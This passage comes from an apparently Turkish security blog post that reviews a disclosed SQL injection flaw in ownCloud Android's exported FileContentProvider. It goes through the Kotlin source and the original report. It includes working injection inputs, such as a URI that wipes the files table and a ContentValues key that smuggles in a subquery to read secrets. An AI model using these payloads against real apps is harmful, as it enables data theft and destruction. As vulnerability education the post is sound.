kaynaklanıyor. Cihazdaki herhangi bir uygulama — hiçbir özel izin istemeden — bu bileşen üzerinden SQL Injection gerçekleştirebiliyor.\n \nRapor, GitHub Security Lab (GHSL) ekibinden Tony Torralba (@atorralba) tarafından hazırlanmış. GHSL, açık kaynak projelerde güvenlik araştırmaları yapan ve responsible disclosure süreçlerini yöneten bir ekip. Orijinal rapora HackerOne #1650264 üzerinden ulaşabilirsiniz.\n \n## Hedef Uygulama: ownCloud Android\n \nownCloud, açık kaynaklı bir self-hosted dosya senkronizasyon ve paylaşım platformu. Temelde Dropbox veya Google Drive gibi servislerin, kullanıcının kendi sunucusunda barındırabildiği bir alternatifi olarak tanımlanabilir.\n \nUygulamanın Android tarafı, kullanıcıların sunucudaki dosyalarına mobil cihaz üzerinden erişmesini sağlıyor. Uygulama içerisinde veri yönetimi ve dosya bilgilerinin tutulması gibi işlemler için Android'in ContentProvider mekanizması aktif olarak kullanılıyor. Zafiyetin odak noktası da tam olarak bu bileşenin veriyi nasıl işlediği.\n \n## Android Sandbox ve Exported Bileşenler\n \nAndroid'de her uygulama bir sandbox içinde çalışır — bir uygulama, diğerinin verilerine, dosyalarına veya bileşenlerine doğrudan erişemez. Bu, Android'in temel güvenlik modelidir. Ancak bazı durumlarda uygulamalar birbirleriyle iletişim kurmak zorundadır: bir planlayıcı uygulamasının Google Takvim'deki etkinliklere erişmesi, bir dosya yöneticisinin bulut depolama uygulamasının verilerini listelemesi gibi.\n \nBir Android bileşeni (Activity, Service, BroadcastReceiver veya ContentProvider) AndroidManifest.xml dosyasında android:exported=\"true\" olarak işaretlendiğinde, cihazdaki diğer uygulamalar bu bileşene erişebilir hale gelir. Bu kasıtlı bir tasarım kararıdır, uygulamalar arası iletişimi mümkün kılar. Ama güvenlik açısından kritik bir anlam taşır: exported=true demek, o bileşenin attack surface'e (saldırı yüzeyine) dahil olması demektir. Eğer exported bileşende yeterli güvenlik kontrolleri yoksa — permission tanımlı değilse, gelen veriler doğrulanmıyorsa — cihazdaki herhangi bir uygulama bu bileşeni kötüye kullanabilir.\n \n## ContentProvider Nedir?\n \nAndroid'de her uygulamanın kendi özel veritabanı vardır. Normalde hiçbir uygulama başka bir uygulamanın veritabanına erişemez. Ama bazen uygulamalar arasında veri paylaşmak gerekir — örneğin bir rehber uygulamasının kişi bilgilerini WhatsApp ile paylaşması gibi. İşte ContentProvider tam olarak bunu yapan Android bileşenidir.\n \nContentProvider'ı database ile dış dünya arasında bir abstraction layer olarak düşünebilirsiniz. Veritabanına doğrudan erişimi engelleyerek, verilerin kontrollü bir şekilde taşınmasını sağlayan standart bir interface sunar. Dört temel CRUD operasyonunu destekler:\n \n- **Create** → insert() — Veritabanına yeni kayıt ekler\n- **Read** → query() — Veritabanından veri okur\n- **Update** → update() — Mevcut bir kaydı günceller\n- **Delete** → delete() — Kayıt siler\n \nBu 4 metod, yazının geri kalanında sürekli karşınıza çıkacak.\n \n## SQL Injection Neden Burada Mümkün?\n \nSQL Injection, dışarıdan gelen verinin SQL komutunun yapısını değiştirebildiği durumlarda ortaya çıkar. ContentProvider bağlamında bu, dışarıdan gelen URI segmentleri, where koşulları veya ContentValues gibi parametrelerin yeterince doğrulanmadan SQL sorgularına yapıştırılması anlamına geliyor. Saldırı uzaktan (internetten) yapılmıyor — saldırganın kurbanın telefonuna zararlı bir uygulama yükletmesi gerekiyor. Ama bu uygulama hiçbir özel Android permission'ı istemiyor bile.\n \n## Bölüm 1: Kaynak Kod İncelemesi — FileContentProvider.kt\n \nŞimdi 1526 satırlık FileContentProvider.kt dosyasını bir code review yapıyormuş gibi baştan sona inceleyeceğiz. Her bölümde önce kodun ne yaptığını anlayacağız,sonra güvenlik açısından değerlendireceğiz.\n \n### 1.1 Sınıf Tanımı ve Temel Yapı (Satır 79–83)\n \n```kotlin\nclass FileContentProvider(val executors: Executors = Executors()) : ContentProvider() {\n    private lateinit var dbHelper: DataBaseHelper\n    private lateinit var uriMatcher: UriMatcher\n```\n \nFileContentProvider sınıfı, Android'in ContentProvider() sınıfını miras alıyor. Bu demek oluyor ki Android sistemi bu sınıfı bir veritabanı kapısı olarak tanıyacak. İki önemli değişken var:\n \n- **dbHelper**: DataBaseHelper tipinde. SQLite veritabanına erişim sağlayan yardımcı sınıf. lateinit demek \"şimdilik boş, sonra dolduracağım\" anlamına geliyor — onCreate() metodunda initialize edilecek.\n- **uriMatcher**: Gelen URI'yi analiz edip hangi tablo üzerinde işlem yapılacağını belirleyen mekanizma. Mesela content://authority/file/5 adresinin \"tek bir dosya\" anlamına geldiğini bu matcher anlıyor.\n \n### 1.2 Manifest Konfigürasyonu — Başlangıç Noktası\n \nKaynak koda bakmadan önce, bu bileşenin AndroidManifest.xml'de nasıl tanımlandığına bakalım:\n \n```xml\n\u003cprovider\n    android:name=\".providers.FileContentProvider\"\n    android:authorities=\"@string/authority\"\n    android:enabled=\"true\"\n    android:exported=\"true\"\n    android:label=\"@string/sync_string_files\"\n    android:syncable=\"true\" />\n```\n \nOrijinal rapor bu satırı AndroidManifest.xml:153 olarak referans veriyor ve şöyle diyor: \"The FileContentProvider provider is exported... All tables in this content provider can be freely interacted with by other apps in the same device.\"\n \nİki kritik sorun var: exported=\"true\" ve hiçbir permission tanımı yok. Bu demek oluyor ki cihazdaki herhangi bir uygulama — zararlı olsun veya olmasın — FileContentProvider'ın tüm CRUD metodlarına sınırsız erişim elde ediyor. Saldırının ilk koşulu daha Manifest'te sağlanmış durumda.\n \n### 1.3 URI Routing: onCreate() (Satır 280–301)\n \n```kotlin\noverride fun onCreate(): Boolean {\n    dbHelper = DataBaseHelper(context)\n    val authority = context?.resources?.getString(R.string.authority)\n    uriMatcher = UriMatcher(UriMatcher.NO_MATCH)\n    uriMatcher.addURI(authority, null, ROOT_DIRECTORY)        // 3\n    uriMatcher.addURI(authority, \"file/\", SINGLE_FILE)        // 1\n    uriMatcher.addURI(authority, \"file/#\", SINGLE_FILE)       // 1\n    uriMatcher.addURI(authority, \"dir/\", DIRECTORY)           // 2\n    uriMatcher.addURI(authority, \"dir/#\", DIRECTORY)          // 2\n    uriMatcher.addURI(authority, \"shares/\", SHARES)           // 4\n    uriMatcher.addURI(authority, \"shares/#\", SHARES)          // 4\n    uriMatcher.addURI(authority, \"capabilities/\", CAPABILITIES) // 5\n    uriMatcher.addURI(authority, \"capabilities/#\", CAPABILITIES) // 5\n    uriMatcher.addURI(authority, \"uploads/\", UPLOADS)         // 6\n    uriMatcher.addURI(authority, \"uploads/#\", UPLOADS)        // 6\n    uriMatcher.addURI(authority, \"cameraUploadsSync/\", CAMERA_UPLOADS_SYNC) // 7\n    uriMatcher.addURI(authority, \"cameraUploadsSync/#\", CAMERA_UPLOADS_SYNC) // 7\n    uriMatcher.addURI(authority, \"quotas/\", QUOTAS)           // 8\n    uriMatcher.addURI(authority, \"quotas/#\", QUOTAS)          // 8\n    return true\n}\n```\n \nCompanion object'te (Satır 1354–1365) bu sabitlerin tanımlarını görüyoruz:\n \n```kotlin\nprivate const val SINGLE_FILE = 1\nprivate const val DIRECTORY = 2\nprivate const val ROOT_DIRECTORY = 3\nprivate const val SHARES = 4\nprivate const val CAPABILITIES = 5\nprivate const val UPLOADS = 6\nprivate const val CAMERA_UPLOADS_SYNC = 7\nprivate const val QUOTAS = 8\n```\n \nHer URI pattern'i bir tamsayı sabitiyle eşleştiriliyor. \"file/\" ve \"file/#\" iki ayrı pattern olarak kayıtlı. Buradaki # işareti \"burada bir sayı olacak\" demek.\n \nAma çok kritik bir güvenlik noktası var: # sadece UriMatcher'ın eşleştirme kuralıdır — gelen değerin gerçekten sayı olduğunu doğrulamaz. file/5 de file/1 OR 1=1 de aynı SINGLE_FILE olarak eşleşir. UriMatcher bir input validation mekanizması değildir. Bu sadece routing içindir. Bu detay, ileride göreceğimiz URI injection zafiyetlerinin temel nedeni.\n \n### 1.4 Veritabanı Yapısı: Tablo Tanımları (Satır 1047–1194)\n \nCode review'da veritabanı şemasını anlamak kritik. createFilesTable() (Satır 1047) ile başlayalım:\n \n```kotlin\nprivate fun createFilesTable(db: SQLiteDatabase) {\n    db.execSQL(\n        \"CREATE TABLE \" + ProviderTableMeta.FILE_TABLE_NAME + \"(\" +\n            ProviderTableMeta._ID + \" INTEGER PRIMARY KEY, \" +\n            ProviderTableMeta.FILE_NAME + \" TEXT, \" +\n            ProviderTableMeta.FILE_PATH + \" TEXT, \" +\n            ProviderTableMeta.FILE_PARENT + \" INTEGER, \" +\n            ProviderTableMeta.FILE_CREATION + \" INTEGER, \" +\n            // ... diğer kolonlar ...\n            ProviderTableMeta.FILE_PRIVATE_LINK + \" TEXT );\"\n    )\n}\n```\n \nDikkat çekici şey: _ID hariç hiçbir kolonda NOT NULL kısıtlaması yok. FILE_NAME, FILE_PATH, FILE_ACCOUNT_OWNER gibi kritik alanlar NULL olabiliyor — veri bütünlüğü açısından zayıf bir tasarım. Ayrıca capabilities, uploads, camera_uploads_sync, user_quotas, user_avatars ve ocshares tabloları da benzer şekilde tanımlanmış.\n \nBu tablolar PoC exploit'lerinde doğrudan hedef alınacak — özellikle files tablosunun path kolonu, çalınan veriyi taşımak için kullanılacak.\n \n### 1.5 Projection Map'ler (Satır 1367–1523)\n \n```kotlin\nprivate val fileProjectionMap = HashMap\u003cString, String>()\ninit {\n    fileProjectionMap[ProviderTableMeta._ID] = ProviderTableMeta._ID\n    fileProjectionMap[ProviderTableMeta.FILE_PARENT] = ProviderTableMeta.FILE_PARENT\n    fileProjectionMap[ProviderTableMeta.FILE_NAME] = ProviderTableMeta.FILE_NAME\n    // ... her izin verilen kolon tek tek listeleniyor ...\n}\n```\n \nDosyada fileProjectionMap, shareProjectionMap, capabilityProjectionMap, uploadProjectionMap, cameraUploadSyncProjectionMap ve quotaProjectionMap olmak üzere 6 ayrı projection map tanımlı. Her biri, ilgili tablo için izin verilen kolon isimlerinin whitelist'i.\n \nquery() metodunda sqlQuery.isStrict = true ile birlikte kullanıldığında, saldırganın projection parametresi üzerinden SQL injection yapması engelleniyor. Orijinal rapor da bunu teyit ediyor: \"note that projection is safe because of the use of a projection map\"\n \nBu, dosyadaki tek düzgün çalışan savunma mekanizması. Ama maalesef sadece projection parametresini koruyor — WHERE koşulundaki, URI segment'lerdeki ve ContentValues key'lerindeki injection'ları engellemez şekilde bırakılmış.\n \n### 1.6 Yetersiz Güvenlik Kontrolü — Tekrar Eden Pattern\n \nHer CRUD metodunun private versiyonunun başında aynı kontrol tekrarlanıyor. Bunu ilk olarak delete() metodunda görelim (Satır 102–105):\n \n```kotlin\nprivate fun delete(db: SQLiteDatabase, uri: Uri, where: String?, whereArgs: Array\u003cString>?): Int {\n    if (where != null && whereArgs == null) {\n        throw IllegalArgumentException(\"Selection not allowed, use parameterized queries\")\n    }\n```\n \nAynı kontrol query() (Satır 311–313) ve update() (Satır 465–467) metodlarında da var. Geliştirici burada iyi niyetli bir güvenlik kontrolü denemiş: \"Eğer where koşulu varsa ama whereArgs yoksa, izin verme\" diyor. Bu iki açıdan yetersiz:\n \n1. **URI'yi kapsamıyor**: Asıl zafiyet uri.pathSegments[1] üzerinden geliyor ve bu kontrol URI'yi hiç kontrol etmiyor. URI'den gelen değer bu kontrolü tamamen bypass ediyor.\n2. **Kolayca bypass ediliyor**: Saldırgan whereArgs olarak boş olmayan bir array gönderip (new String[]{\"a\"}) where parametresine istediği SQL kodunu enjekte edebilir. Kontrol yalnızca where != null VE whereArgs == null durumunu yakalıyor.\n \nBu, false sense of security olarak bilinen duruma bir örnektir — kısmi bir kontrol, geliştiriciye \"burası güvende\" yanılgısı verir.\n \n## Bölüm 2: CRUD Metodlarındaki Zafiyetler\n \nKaynak kodu incelediğimize göre, şimdi orijinal raporun tespit ettiği her injection noktasını kaynak kodla eşleştirelim. Rapor, ContentProvider'ın 4 CRUD metodunun her birini ayrı ayrı analiz etmiş.\n \n### 2.1 delete() Metodu — 7 Injection Noktası\n \nOrijinal rapor şöyle başlıyor: \"User input enters the content provider through the three parameters of this method: uri, where, whereArgs\"\n \nYani delete() metodunun 3 parametresinin hepsi potansiyel saldırı girdisi. Public delete() metodu (Satır 85–100) transaction yönetimi yapıp gerçek işi private versiyona devrediyor:\n \n```kotlin\noverride fun delete(uri: Uri, where: String?, whereArgs: Array\u003cString>?): Int {\n    val count: Int\n    val db = dbHelper.writableDatabase\n    db.beginTransaction()\n    try {\n        count = delete(db, uri, where, whereArgs)\n        db.setTransactionSuccessful()\n    } finally {\n        db.endTransaction()\n    }\n    context?.contentResolver?.notifyChange(uri, null)\n    return count\n}\n```\n \ndbHelper.writableDatabase ile yazılabilir veritabanı bağlantısı alınıyor — hem okuma hem silme/ekleme/güncelleme yapılabilir demek. Transaction \"ya hep ya hiç\" mantığında çalışır: içindeki tüm işlemler başarılıysa commit edilir (setTransactionSuccessful), değilse hepsi geri alınır. finally bloğu, hata olsa bile transaction'ı kapatmayı garanti eder. notifyChange ile \"veritabanı değişti\" sinyali gönderiliyor ki veriyi dinleyen UI bileşenleri ekranı güncelleyebilsin.\n \nŞimdi zafiyetlerin yaşandığı private delete() metoduna (Satır 102–173) bakalım:\n \n#### Injection 1–2: SINGLE_FILE ve DIRECTORY — URI Path Segment Injection\n \n```kotlin\nSINGLE_FILE -> {\n    val c = query(uri, null, where, whereArgs, null)\n    var remoteId: String? = \"\"\n    if (c.moveToFirst()) {\n        remoteId = c.getStringFromColumnOrThrow(ProviderTableMeta.FILE_REMOTE_ID)\n        c.close()\n    }\n    Timber.d(\"Removing FILE $remoteId\")\n    count = db.delete(\n        ProviderTableMeta.FILE_TABLE_NAME,\n        ProviderTableMeta._ID + \"=\" + uri.pathSegments[1] +     // ← ZAFİYET #1\n            if (!TextUtils.isEmpty(where))\n                \" AND ($where)\"                                   // ← ZAFİYET #2\n            else \"\", whereArgs\n    )\n}\n```\n \nSatır 121'e dikkat: uri.pathSegments[1] değeri doğrudan SQL string'ine string concatenation (+) ile ekleniyor. Hiçbir sanitization, validation veya parameterized query yok.\n \nNormalde bir ContentProvider'a content://com.owncloud.android/file/5 gibi bir URI gönderilir. Burada 5 kısmı uri.pathSegments[1] ile alınır ve bir sayı olmalıdır. Ama hatırlayın: UriMatcher'ın # pattern'i bunu doğrulamıyor. Saldırgan buraya SQL kodu gönderebilir.\n \nBir saldırgan şu URI'yi gönderdiğinde:\n \n```\ncontent://com.owncloud.android/file/1 OR 1=1 --\n```\n \nOluşan SQL:\n \n```sql\nDELETE FROM files WHERE _id = 1 OR 1=1 --\n```\n \n1=1 her zaman doğru olduğundan tablodaki TÜM dosya kayıtları silinir. -- ise SQL'de yorum işareti — sonraki her şeyi devre dışı bırakır.\n \nİkinci injection noktası where parametresi: \" AND ($where)\" kısmı da dışarıdan geliyor. Parantez içine alınmış olması onu güvenli yapmıyor. Saldırgan where parametresine \"1=1) OR (1=1\" gibi bir değer gönderirse, parantezleri kırıp SQL yapısını değiştirebilir.\n \nAynı pattern DIRECTORY bloğunda (Satır 152–160) da birebir tekrarlanıyor:\n \n```kotlin\nDIRECTORY -> {\n    // ... recursive silme ...\n    count += db.delete(\n        ProviderTableMeta.FILE_TABLE_NAME,\n        ProviderTableMeta._ID + \"=\" + uri.pathSegments[1] +  // ← AYNI ZAFİYET\n            if (!TextUtils.isEmpty(where))\n                \" AND ($where)\"\n            else \"\", whereArgs\n    )\n}\n```\n \n#### Injection 3–7: where Parametresi ile Doğrudan Injection\n \n```kotlin\nROOT_DIRECTORY ->\n    count = db.delete(ProviderTableMeta.FILE_TABLE_NAME, where, whereArgs)\nCAPABILITIES ->\n    count = db.delete(ProviderTableMeta.CAPABILITIES_TABLE_NAME, where, whereArgs)\nUPLOADS ->\n    count = db.delete(ProviderTableMeta.UPLOADS_TABLE_NAME, where, whereArgs)\nCAMERA_UPLOADS_SYNC ->\n    count = db.delete(ProviderTableMeta.CAMERA_UPLOADS_SYNC_TABLE_NAME, where, whereArgs)\nQUOTAS ->\n    count = db.delete(ProviderTableMeta.USER_QUOTAS_TABLE_NAME, where, whereArgs)\n```\n \nOrijinal rapor bu 5 satırın her birini // injection olarak işaretlemiş. İlk bakışta \"where ve whereArgs birlikte gidiyor, bu parameterized query değil mi?\" diye düşünebilirsiniz. Ama dikkat: where parametresinin içeriği dışarıdan geliyor! Android ContentProvider API'sinde where parametresi bir SQL WHERE cümlesidir. Normalde geliştiriciler ? yer tutucuları kullanmalı, ama ContentProvider'ın doğası gereği where string'i dışarıdan gelen uygulamadan alınır. Eğer ContentProvider exported ise, saldırgan bu string'e istediğini yazabilir.\n \nSatır 103'teki kontrol (where != null && whereArgs == null) sadece whereArgs'ın null olma durumunu kontrol ediyor. Saldırgan whereArgs olarak boş olmayan bir array gönderip where parametresine SQL kodu enjekte edebilir.\n \nDikkat edilmesi gereken bir ayrıntı: SHARES bloğunda db.delete() yerine Room DAO kullanılıyor:\n \n```kotlin\nSHARES -> count =\n    OwncloudDatabase.getDatabase(MainApp.appContext).shareDao().deleteShare(uri.pathSegments[1])\n```\n \nRoom, Android'in modern ORM kütüphanesi ve sorguları derleme zamanında kontrol eder — bu yüzden SHARES'in delete işlemi güvenli. Ama bu tutarlılık diğer tablolara taşınmamış.\n \n### 2.2 insert() Metodu — ContentValues Key Injection\n \nOrijinal rapor şöyle diyor: \"The values parameter reaches the following dangerous arguments without sanitization.\"\n \nPublic insert() metodu (Satır 183–195) yine transaction wrapper'ı ile çalışıyor ve gerçek işi private versiyona devrediyor. Private insert() metodu (Satır 197–278):\n \n```kotlin\nprivate fun insert(db: SQLiteDatabase, uri: Uri, values: ContentValues?): Uri {\n    when (uriMatcher.match(uri)) {\n        ROOT_DIRECTORY, SINGLE_FILE -> {\n            val remotePath = values?.getAsString(ProviderTableMeta.FILE_PATH)\n            val accountName = values?.getAsString(ProviderTableMeta.FILE_ACCOUNT_OWNER)\n            val projection = arrayOf(ProviderTableMeta._ID, ProviderTableMeta.FILE_PATH,\n                ProviderTableMeta.FILE_ACCOUNT_OWNER)\n            val where = \"${ProviderTableMeta.FILE_PATH}=? AND ${ProviderTableMeta.FILE_ACCOUNT_OWNER}=?\"\n            val whereArgs = arrayOf\u003cString>()\n            // ...\n            val doubleCheck = query(uri, projection, where, whereArgs, null)\n            return if (!doubleCheck.moveToFirst()) {\n                doubleCheck.close()\n                val fileId = db.insert(ProviderTableMeta.FILE_TABLE_NAME, null, values)  // injection\n                // ...\n            }\n        }\n        CAPABILITIES -> {\n            val capabilityId = db.insert(ProviderTableMeta.CAPABILITIES_TABLE_NAME, null, values)  // injection\n            // ...\n        }\n        UPLOADS -> {\n            val uploadId = db.insert(ProviderTableMeta.UPLOADS_TABLE_NAME, null, values)  // injection\n            // ...\n        }\n        CAMERA_UPLOADS_SYNC -> {\n            val cameraUploadId = db.insert(\n                ProviderTableMeta.CAMERA_UPLOADS_SYNC_TABLE_NAME, null, values  // injection\n            )\n            // ...\n        }\n        QUOTAS -> {\n            val quotaId = db.insert(\n                ProviderTableMeta.USER_QUOTAS_TABLE_NAME, null, values  // injection\n            )\n            // ...\n        }\n    }\n}\n```\n \nBurada ilginç bir detay var: Satır 204'te where koşulunda ? yer tutucular kullanılmış — doğru yöntem, parameterized query. Bu, geliştirici ekibinin güvenli sorgu yazma konusunda farkındalığı olduğunu gösteriyor. Ama aynı metod, values parametresini hiç doğrulamadan db.insert()'e geçiyor.\n \nContentValues'in gizli tehlikesi nedir? ContentValues bir key-value yapısı. Key'ler kolon adları, value'lar ise veriler. Normalde value'lar güvenlidir çünkü Android bunları parameterized query'ye çevirir. Ama key'ler (kolon adları) doğrudan SQL string'ine yazılır ve escape edilmez.\n \nSaldırgan şöyle bir ContentValues oluşturabilir:\n \n```java\nContentValues values = new ContentValues();\nvalues.put(\"normal_column\", \"normal_value\");\nvalues.put(\"etag=?,path=(SELECT password FROM secret_table) --\", \"a\");\n```\n \nAndroid, ContentValues'i SQL'e çevirirken oluşan INSERT:\n \n```sql\nINSERT INTO files (normal_column, etag=?,path=(SELECT password FROM secret_table) --)\nVALUES (?, ?)\n```\n \nKey kısmı escape edilmeden doğrudan SQL'e girmiş durumda! Bu çok güzel bir vektör çünkü çoğu geliştirici ContentValues'in tamamen güvenli olduğunu varsayar. Raporun ana PoC exploit'i tam olarak bu tekniği kullanıyor — birazdan göreceğiz.\n \nOrijinal raporun remediation bölümü bu konuda açık: \"This includes the keys in ContentValues objects, since those are used as column names in insert and update calls.\"\n \n> **ContentValues Key Injection Dersi:** ContentValues'in value'ları güvenlidir (parameterized). Ama key'leri (kolon adları) escape edilmez ve doğrudan SQL'e yazılır. Exported ContentProvider'larda bu, ciddi bir injection vektörüdür.\n \n### 2.3 query() Metodu — Selection, SortOrder ve URI Injection\n \nOrijinal rapor: \"User input enters the content provider through the five parameters of this method\"\n \nquery() metodu (Satır 304–404) 5 parametre alıyor ve bunlardan projection güvenli, ama selection, sortOrder ve URI segment'leri tehlikeli:\n \n```kotlin\noverride fun query(\n    uri: Uri,\n    projection: Array\u003cString>?,\n    selection: String?,\n    selectionArgs: Array\u003cString>?,\n    sortOrder: String?\n): Cursor {\n    if (selection != null && selectionArgs == null) {\n        throw IllegalArgumentException(\"Selection not allowed, use parameterized queries\")\n    }\n    val db: SQLiteDatabase = dbHelper.writableDatabase\n    val sqlQuery = SQLiteQueryBuilder()\n    sqlQuery.isStrict = true\n    sqlQuery.tables = ProviderTableMeta.FILE_TABLE_NAME\n```\n \nisStrict = true iyi bir güvenlik ayarı. Strict modda SQLiteQueryBuilder, projection map'te olmayan kolonlara erişimi engeller. Ama appendWhere üzerinden gelen injection'ları çözmez.\n \n#### appendWhere() ile URI Injection\n \n```kotlin\nDIRECTORY -> {\n    val folderId = uri.pathSegments[1]\n    sqlQuery.appendWhere(\n        ProviderTableMeta.FILE_PARENT + \"=\" + folderId          // ← ZAFİYET\n    )\n    sqlQuery.projectionMap = fileProjectionMap\n}\nSINGLE_FILE -> {\n    if (uri.pathSegments.size > 1) {\n        sqlQuery.appendWhere(\n            ProviderTableMeta._ID + \"=\" + uri.pathSegments[1]   // ← ZAFİYET\n        )\n    }\n    sqlQuery.projectionMap = fileProjectionMap\n}\n```\n \nuri.pathSegments[1] değeri folderId değişkenine atanıyor ve doğrudan appendWhere içinde SQL string'ine yapıştırılıyor. Saldırgan URI üzerinden SQL kodu enjekte edebilir.\n \nAynı pattern UPLOADS (Satır 362–367), CAMERA_UPLOADS_SYNC (Satır 369–374) ve QUOTAS (Satır 376–381) bloklarının hepsinde tekrarlanıyor:\n \n```kotlin\nUPLOADS -> {\n    sqlQuery.tables = ProviderTableMeta.UPLOADS_TABLE_NAME\n    if (uri.pathSegments.size > 1) {\n        sqlQuery.appendWhere(ProviderTableMeta._ID + \"=\" + uri.pathSegments[1])  // ← ZAFİYET\n    }\n    sqlQuery.projectionMap = uploadProjectionMap\n}\n```\n \n#### Tutarsız Güvenlik Uygulaması: CAPABILITIES Bloğu\n \nAma şimdi çok ilginç bir detaya bakalım (Satır 355–361):\n \n```kotlin\nCAPABILITIES -> {\n    sqlQuery.tables = ProviderTableMeta.CAPABILITIES_TABLE_NAME\n    if (uri.pathSegments.size > 1) {\n        sqlQuery.appendWhereEscapeString(\n            ProviderTableMeta._ID + \"=\" + uri.pathSegments[1]\n        )\n    }\n    sqlQuery.projectionMap = capabilityProjectionMap\n}\n```\n \nDikkat: burada appendWhere yerine appendWhereEscapeString kullanılmıştır. Bu metod, gelen string'i tek tırnak içine alıp escape eder. Bu, geliştirici ekipten birinin SQL Injection riskinin farkında olduğunu gösteriyor. Ama maalesef sadece CAPABILITIES bloğuna uygulamışlar — diğer tüm bloklar güvensiz kalmış.\n \nBu, code review'da çok sık karşılaşılan bir durumdur; inconsistent security controls . Bir güvenlik kontrolü ya her yere uygulanmalıdır ya da hiçbir yere.\n \n#### SHARES Bloğu: selection ve sortOrder Injection\n \n```kotlin\nSHARES -> {\n    val supportSqlQuery = SupportSQLiteQueryBuilder\n        .builder(ProviderTableMeta.OCSHARES_TABLE_NAME)\n        .columns(computeProjection(projection))\n        .selection(selection, selectionArgs)                    // ← INJECTION\n        .orderBy(\n            if (TextUtils.isEmpty(sortOrder)) {\n                sortOrder                                       // ← INJECTION\n            } else {\n                ProviderTableMeta.OCSHARES_DEFAULT_SORT_ORDER\n            }\n        ).create()\n \nval newDb: SupportSQLiteDatabase =\n        OwncloudDatabase.getDatabase(MainApp.appContext).openHelper.writableDatabase\n    return newDb.query(supportSqlQuery)\n}\n```\n \n**selection injection**: selection parametresi WHERE koşulunu oluşturuyor. Saldırgan buraya SQL subquery'ler enjekte edebilir. Raporun blind SQL injection PoC'si tam olarak bu noktayı hedef alıyor.\n \n**sortOrder injection**: ORDER BY kısmına SQL enjekte etmek daha zor ama yine de mümkün. Saldırgan CASE WHEN (subquery) THEN column1 ELSE column2 END gibi bir yapı kullanarak blind injection yapabilir.\n \n**Koddaki logic bug**: if (TextUtils.isEmpty(sortOrder)) koşuluna dikkat edersek, isEmpty true olduğunda (yani sortOrder boş olduğunda) sortOrder kullanılıyor. Bu bir logic bug — boş olan değeri kullanıyor. Muhtemelen koşul ters yazılmış (isEmpty yerine !isEmpty olmalıydı). Ama güvenlik açısından fark etmiyor çünkü her iki durumda da injection mümkün.\n \n#### computeProjection() — Neden Projection Güvenli? (Satır 407–442)\n \n```kotlin\nprivate fun computeProjection(projectionIn: Array\u003cString>?): Array\u003cString?> {\n    if (!projectionIn.isNullOrEmpty()) {\n        val projection = arrayOfNulls\u003cString>(projectionIn.size)\n        for (i in 0 until projectionIn.size) {\n            val userColumn = projectionIn[i]\n            val column = shareProjectionMap[userColumn]\n            if (column != null) {\n                projection[i] = column\n                continue\n            }\n            throw IllegalArgumentException(\"Invalid column \" + projectionIn[i])\n        }\n        return projection\n    }\n    // ...\n}\n```\n \nBu fonksiyon, gelen her kolon adını shareProjectionMap'te arıyor. Eğer map'te yoksa IllegalArgumentException fırlatıyor. Bu, whitelist tabanlı doğrulama — SQL injection'a karşı en etkili savunma. Rapor da bunu teyit ediyor.\n \n### 2.4 update() Metodu\n \nOrijinal rapor: \"The values and selection parameters reach the following dangerous arguments without sanitization.\"\n \nupdate() metodu (Satır 458–486) en tehlikeli olanı. Neden? Çünkü hem ContentValues key injection (insert'teki gibi) hem de WHERE clause injection (delete'teki gibi) aynı anda mümkün:\n \n```kotlin\nprivate fun update(\n    db: SQLiteDatabase, uri: Uri, values: ContentValues?,\n    selection: String?, selectionArgs: Array\u003cString>?\n): Int {\n    if (selection != null && selectionArgs == null) {\n        throw IllegalArgumentException(\"Selection not allowed, use parameterized queries\")\n    }\n    when (uriMatcher.match(uri)) {\n        DIRECTORY -> return 0\n        SHARES -> return values?.let {\n            OwncloudDatabase.getDatabase(context!!).shareDao()\n                .update(OCShareEntity.fromContentValues(it)).toInt()\n        } ?: 0\n        CAPABILITIES -> return db.update(\n            ProviderTableMeta.CAPABILITIES_TABLE_NAME, values, selection, selectionArgs)  // injection\n        UPLOADS -> {\n            val ret = db.update(\n                ProviderTableMeta.UPLOADS_TABLE_NAME, values, selection, selectionArgs)  // injection\n            trimSuccessfulUploads(db)\n            return ret\n        }\n        CAMERA_UPLOADS_SYNC -> return db.update(\n            ProviderTableMeta.CAMERA_UPLOADS_SYNC_TABLE_NAME, values, selection, selectionArgs)  // injection\n        QUOTAS -> return db.update(\n            ProviderTableMeta.USER_QUOTAS_TABLE_NAME, values, selection, selectionArgs)  // injection\n        else -> return db.update(\n            ProviderTableMeta.FILE_TABLE_NAME, values, selection, selectionArgs)  // injection\n    }\n}\n```\n \n- **SHARES bloğu güvenli**: Room DAO kullanılıyor, derleme zamanı kontrol var.\n- **DIRECTORY bloğu**: return 0 ile herhangi bir işlem yapılmıyor — yorum satırı (//updateFolderSize) işlevin devre dışı bırakıldığını gösteriyor.\n- **Diğer tüm bloklar**: db.update() çağrısında hem values (ContentValues key injection) hem selection (WHERE injection) doğrulanmadan aktarılıyor.\n \nBu, saldırgana veritabanındaki herhangi bir satırı, herhangi bir değerle güncelleme yeteneği veriyor. Raporun ana PoC exploit'i tam olarak update() metodunu hedef alıyor.\n \n### 1.7 Ek Gözlem: trimSuccessfulUploads() — rawQuery (Satır 1328–1352)\n \n```kotlin\nprivate fun trimSuccessfulUploads(db: SQLiteDatabase) {\n    var c: Cursor? = null\n    try {\n        c = db.rawQuery(\n            \"delete from \" + ProviderTableMeta.UPLOADS_TABLE_NAME +\n                \" where \" + ProviderTableMeta.UPLOADS_STATUS + \" == \" +\n                UploadsStorageManager.UploadStatus.UPLOAD_SUCCEEDED.value +\n                \" and \" + ProviderTableMeta._ID +\n                \" not in (select \" + ProviderTableMeta._ID +\n                \" from \" + ProviderTableMeta.UPLOADS_TABLE_NAME +\n                \" where \" + ProviderTableMeta.UPLOADS_STATUS + \" == \" +\n                UploadsStorageManager.UploadStatus.UPLOAD_SUCCEEDED.value +\n                \" order by \" + ProviderTableMeta.UPLOADS_UPLOAD_END_TIMESTAMP +\n                \" desc limit \" + MAX_SUCCESSFUL_UPLOADS +\n                \")\", null\n        )\n        c!!.moveToFirst() // do something with the cursor, or deletion doesn't happen; true story\n    } catch (e: Exception) {\n        Timber.e(e, \"Something wrong trimming successful uploads...\")\n    } finally {\n        c?.close()\n    }\n}\n```\n \nrawQuery() doğrudan ham SQL çalıştırır. Bu spesifik durumda kullanıcı girdisi kullanılmıyor — tüm değerler sabit olduğu için doğrudan SQL Injection yok. Ama rawQuery kullanımı her zaman dikkatle incelenmeli: eğer ileride bu metoda kullanıcı girdisi eklenirse, anında zafiyet doğar.\n \nİlginç bir Android quirk'ü de burada gizli: c!!.moveToFirst() satırı. Koddaki yorum çok açıklayıcı: \"do something with the cursor, or deletion doesn't 